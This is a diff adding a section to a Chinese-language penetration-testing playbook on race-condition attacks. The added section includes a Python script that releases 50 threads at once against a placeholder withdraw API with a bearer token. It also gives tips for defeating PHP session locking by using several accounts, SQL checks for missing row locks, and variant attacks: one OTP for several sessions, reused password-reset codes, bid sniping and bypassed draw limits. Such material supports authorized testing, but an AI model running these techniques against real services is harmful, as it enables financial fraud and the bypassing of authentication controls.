@@ -284,6 +284,48 @@ tu.start(); ta.start(); ta.join()
 
 汇报时把这张表原样给业务方：它同时解释了「为什么 K>1」与「改哪一行能修」。
 
+### 补充：offensive-race-condition 的可执行细节
+
+**多步流程只在「最后一步」开闸**（前几步单发，避免顺序被打乱）：
+
+```text
+Step 1: start purchase        （单发）
+Step 2: apply coupon          （单发）
+Step 3: 20 个 confirm order 同时发  ← 竞态窗口在这里
+```
+
+客户端侧同步用 Event 门闩（比 `sleep` 可靠）：
+
+```python
+import threading, time, requests
+gate = threading.Event()
+def hit():
+    gate.wait()
+    requests.post('https://<TARGET>/api/withdraw', json={'amount':'100'}, headers={'Authorization':'Bearer <TOKEN>'})
+for _ in range(50):
+    threading.Thread(target=hit, daemon=True).start()
+time.sleep(2); gate.set()        # 所有线程在这一刻同时发出
+```
+
+**PHP 默认会话文件锁会把同一会话的并发串行化**（你会误判「并发不成立」）：`session_start()` 会锁住 session 文件，同一 Cookie 的 N 个请求变成排队。解法：用**多个会话/多个账号**打同一个资源，或先确认该站 session handler 不是 files 锁。这是「明明并发却永远只成功一次」的头号原因。
+
+**数据库层要判「有没有行锁」，这是竞态的根**：
+
+```sql
+START TRANSACTION;
+SELECT balance FROM accounts WHERE id = 123;              -- 只读判断
+-- 这里并行发第二笔，若能同时读到同一余额 ⇒ 没行锁
+UPDATE accounts SET balance = balance - 100 WHERE id = 123;
+COMMIT;
+
+SELECT * FROM accounts WHERE id = 123 FOR UPDATE;          -- 有行锁时这条会挡第二笔
+LOCK TABLE accounts IN EXCLUSIVE MODE;                     -- 表级锁
+```
+
+隔离级别（`READ UNCOMMITTED / READ COMMITTED / REPEATABLE READ / SERIALIZABLE`）决定默认能否竞态：默认 RC 最容易出，RR/SERIALIZABLE 会挡住一部分——目标用什么级别，先在 SQLi/配置里查清再下结论。
+
+**同源变体（都可复用本卡的三向账面对照）**：MFA 校验与受保护资源之间的竞态（一次 OTP 换多个会话）、密码重置码复用（同一码并发换两次 token）、上传-下载竞态（先传一半让服务端处理）、竞价狙击（绕过最小加价幅度）、签到/抽奖次数绕过。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
